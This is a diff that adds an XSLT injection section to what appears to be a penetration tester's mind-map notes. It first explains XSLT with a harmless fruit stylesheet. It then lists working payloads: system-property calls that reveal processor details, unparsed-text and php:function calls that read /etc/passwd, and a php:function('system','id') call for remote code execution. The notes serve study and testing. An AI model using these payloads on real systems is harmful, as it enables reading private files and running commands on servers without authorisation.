@@ -1423,6 +1423,29 @@
 <node TEXT="send payloads above to query" ID="ID_1577279790" CREATED="1797821195941" MODIFIED="1797821206278"/>
 </node>
 </node>
+<node TEXT="XSLT Injection" ID="ID_161535059" CREATED="1797821232746" MODIFIED="1797821233458">
+<node TEXT="eXtensible Stylesheet Language Transformation (XSLT) - a language enabling the transformation of XML documents" ID="ID_1958921934" CREATED="1797825018617" MODIFIED="1797825033342">
+<node TEXT="&lt;xsl:template&gt;" ID="ID_1555334528" CREATED="1797825820229" MODIFIED="1797825821532"/>
+<node TEXT="&lt;xsl:value-of&gt;" ID="ID_1661368175" CREATED="1797825834816" MODIFIED="1797825837877"/>
+<node TEXT="&lt;xsl:for-each&gt;" ID="ID_71636334" CREATED="1797825848055" MODIFIED="1797825849576"/>
+<node TEXT="&lt;?xml version=&quot;1.0&quot;?&gt;&#xa;&lt;xsl:stylesheet version=&quot;1.0&quot; xmlns:xsl=&quot;http://www.w3.org/1999/XSL/Transform&quot;&gt;&#xa;    &lt;xsl:template match=&quot;/fruits&quot;&gt;&#xa;        Here are all the fruits:&#xa;        &lt;xsl:for-each select=&quot;fruit&quot;&gt;&#xa;            &lt;xsl:value-of select=&quot;name&quot;/&gt; (&lt;xsl:value-of select=&quot;color&quot;/&gt;)&#xa;        &lt;/xsl:for-each&gt;&#xa;    &lt;/xsl:template&gt;&#xa;&lt;/xsl:stylesheet&gt;" ID="ID_131612409" CREATED="1797826010771" MODIFIED="1797826012835">
+<node TEXT="&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;&#xa;&lt;fruits&gt;&#xa;    &lt;fruit&gt;&#xa;        &lt;name&gt;Apple&lt;/name&gt;&#xa;        &lt;color&gt;Red&lt;/color&gt;&#xa;        &lt;size&gt;Medium&lt;/size&gt;&#xa;    &lt;/fruit&gt;&#xa;    &lt;fruit&gt;&#xa;        &lt;name&gt;Banana&lt;/name&gt;&#xa;        &lt;color&gt;Yellow&lt;/color&gt;&#xa;        &lt;size&gt;Medium&lt;/size&gt;&#xa;    &lt;/fruit&gt;&#xa;    &lt;fruit&gt;&#xa;        &lt;name&gt;Strawberry&lt;/name&gt;&#xa;        &lt;color&gt;Red&lt;/color&gt;&#xa;        &lt;size&gt;Small&lt;/size&gt;&#xa;    &lt;/fruit&gt;&#xa;&lt;/fruits&gt;" ID="ID_1817314526" CREATED="1797826041842" MODIFIED="1797826044201"/>
+</node>
+</node>
+<node TEXT="Exploitation" ID="ID_1044841763" CREATED="1797834682473" MODIFIED="1797834686212">
+<node TEXT="Information Disclosure" ID="ID_1765285280" CREATED="1797834693330" MODIFIED="1797834694592">
+<node TEXT="Version: &lt;xsl:value-of select=&quot;system-property(&apos;xsl:version&apos;)&quot; /&gt;&#xa;&lt;br/&gt;&#xa;Vendor: &lt;xsl:value-of select=&quot;system-property(&apos;xsl:vendor&apos;)&quot; /&gt;&#xa;&lt;br/&gt;&#xa;Vendor URL: &lt;xsl:value-of select=&quot;system-property(&apos;xsl:vendor-url&apos;)&quot; /&gt;&#xa;&lt;br/&gt;&#xa;Product Name: &lt;xsl:value-of select=&quot;system-property(&apos;xsl:product-name&apos;)&quot; /&gt;&#xa;&lt;br/&gt;&#xa;Product Version: &lt;xsl:value-of select=&quot;system-property(&apos;xsl:product-version&apos;)&quot; /&gt;" ID="ID_1359826617" CREATED="1797834700670" MODIFIED="1797834702051"/>
+</node>
+<node TEXT="Local File Inclusion (LFI)" ID="ID_896793812" CREATED="1797834718996" MODIFIED="1797834719573">
+<node TEXT="&lt;xsl:value-of select=&quot;unparsed-text(&apos;/etc/passwd&apos;, &apos;utf-8&apos;)&quot; /&gt;" ID="ID_649696722" CREATED="1797834765273" MODIFIED="1797834766684"/>
+<node TEXT="&lt;xsl:value-of select=&quot;php:function(&apos;file_get_contents&apos;,&apos;/etc/passwd&apos;)&quot; /&gt;" ID="ID_1071492887" CREATED="1797834787955" MODIFIED="1797834788937"/>
+</node>
+<node TEXT="Remote Code Execution (RCE)" ID="ID_1740728520" CREATED="1797834805728" MODIFIED="1797834806227">
+<node TEXT="&lt;xsl:value-of select=&quot;php:function(&apos;system&apos;,&apos;id&apos;)&quot; /&gt;" ID="ID_782316280" CREATED="1797834812566" MODIFIED="1797834813938"/>
+</node>
+</node>
+</node>
+</node>
 </node>
 </node>
 </map>
